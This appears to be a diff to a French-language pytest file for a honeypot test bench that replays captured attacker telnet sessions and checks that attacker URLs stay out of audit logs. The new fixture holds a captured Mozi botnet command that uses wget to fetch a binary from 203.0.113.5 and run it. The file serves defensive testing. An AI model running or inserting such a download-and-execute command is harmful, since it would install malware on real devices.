@@ -19,7 +19,12 @@ PASSAGE = "20261211120000-0123abcd"
 pytestmark = pytest.mark.skipif(os.geteuid() == 0, reason="mode essai refusé sous root")
 
 
-def _rapport(racine, *, charge=True, exploit=None, loader=True):
+REJEU = {"session": "20261211T110844Z-b5d620e25890", "decor": "arm6",
+         "chaine": ["20261211T110844Z-b5d620e25890", "20261211T115258Z-333f32b18f7f"], "debuts": [2],
+         "commandes": ["enable", "sh", "cd /tmp;wget http://203.0.113.5:8088/Mozi.m;./Mozi.m"]}
+
+
+def _rapport(racine, *, charge=True, exploit=None, loader=True, rejeu=True):
     d = racine / "var/lib/secubox-sas-banc/passages" / PASSAGE
     d.mkdir(parents=True, exist_ok=True)
     r = {"id": PASSAGE,
@@ -28,6 +33,8 @@ def _rapport(racine, *, charge=True, exploit=None, loader=True):
     if exploit:
         r["analyse"] = {"format": "secubox-sas-banc/analyse/1",
                         "exploits": [{"id": exploit, "nature": "exploit", "flux": 3}]}
+    if rejeu:
+        r["rejeu"] = REJEU
     if loader:
         r["relais_autorise"] = [{"schema": "http", "hote": "203.0.113.5", "port": 8088,
                                  "nom": "Mozi.m", "chemin": "/Mozi.m"}]
@@ -43,7 +50,7 @@ def _racine(tmp_path, *, banc=True, pensionnaire=True, **kw):
     (r / "var/log/secubox").mkdir(parents=True)
     mod = r / "etc/secubox/devicelab/modeles.d"
     mod.mkdir(parents=True)
-    (mod / "generique.toml").write_text("nom='generique'\n")
+    (mod / "iot-telnet-busybox.toml").write_text("nom='iot-telnet-busybox'\n")
     (mod / "routeur-upnp-realtek.toml").write_text("nom='routeur-upnp-realtek'\n")
     if banc:
         (r / "etc/secubox/devicelab/banc").write_text("gk6\n")
@@ -96,20 +103,32 @@ def test_sur_banc_ecrit_demande(tmp_path):
     assert os.lstat(d).st_mode & 0o777 == 0o640
     assert os.lstat(d).st_uid == os.geteuid()  # essai : propriétaire = appelant (prod : secubox-devicelab)
     corps = json.loads(d.read_text())
-    assert corps == {"acteur": "vivarium", "modele": "routeur-upnp-realtek", "session": PASSAGE,
-                     "mode": "emule", "passage": PASSAGE, "catalogue": "vivarium/upnp-soap-wanipconn"}
+    # Forme LOT 1 (passage ordinaire de DeviceLab) : aucun mode C2, aucune URL.
+    assert corps == {"acteur": "vivarium", "modele": "routeur-upnp-realtek", "session": PASSAGE}
     assert _audit(r)[-1]["raison"] == "armee" and _audit(r)[-1]["passage"] == PASSAGE
 
 
-def test_session_exportee_root_only_et_loader_jamais_journalise(tmp_path):
+def test_session_exportee_rejouable_et_rien_dans_l_audit(tmp_path):
     r = _racine(tmp_path, exploit="upnp-soap-wanipconn")
     _lancer(r)
     s = r / "var/lib/secubox-devicelab-sessions" / (PASSAGE + ".jsonl")
-    assert s.exists() and os.lstat(s).st_mode & 0o777 == 0o600
-    # L'URL réelle (hôte non masqué) ne vit QUE dans la session root-only ; jamais dans l'audit ni la demande-file.
-    assert "203.0.113.5" in s.read_text()
-    assert "203.0.113.5" not in _demande(r).read_text()
+    # Mêmes droits que les sessions DeviceLab existantes (prod : root:secubox-devicelab), jamais lisible par tous.
+    assert s.exists() and os.lstat(s).st_mode & 0o777 == 0o640
+    sys.path.insert(0, str(PKG))
+    from sas_banc import rejeu
+    info = rejeu.lire_session(s)  # lisible comme une session sas-telnet capturée
+    assert [c["commande"] for c in info["commandes"]] == REJEU["commandes"]
+    assert info["chaine"] == REJEU["chaine"] and info["decor"] == "arm6"
+    assert info["commandes"][2].get("session") == 2  # rupture de chaîne restituée
+    assert "203.0.113" not in _demande(r).read_text()
     assert "203.0.113" not in (r / "var/log/secubox/audit.log").read_text()
+
+
+def test_sans_rejeu_n_ecrit_rien(tmp_path):
+    r = _racine(tmp_path, rejeu=False)
+    p = _lancer(r)
+    assert p.returncode == 0 and not _demande(r).exists()
+    assert _audit(r)[-1]["raison"] == "rien_a_detoner"
 
 
 def test_sans_charge_n_ecrit_rien(tmp_path):
@@ -134,7 +153,7 @@ def test_remplacement_atomique(tmp_path):
     _lancer(r)
     reps = list((r / "run/secubox-devicelab").glob("*demande-file*"))
     assert [p.name for p in reps] == ["demande-file"]  # aucun temporaire laissé
-    assert json.loads(_demande(r).read_text())["modele"] == "generique"
+    assert json.loads(_demande(r).read_text())["modele"] == "iot-telnet-busybox"
 
 
 def test_ecrivain_refuse_sous_root_marqueur_est_un_controle_reel():
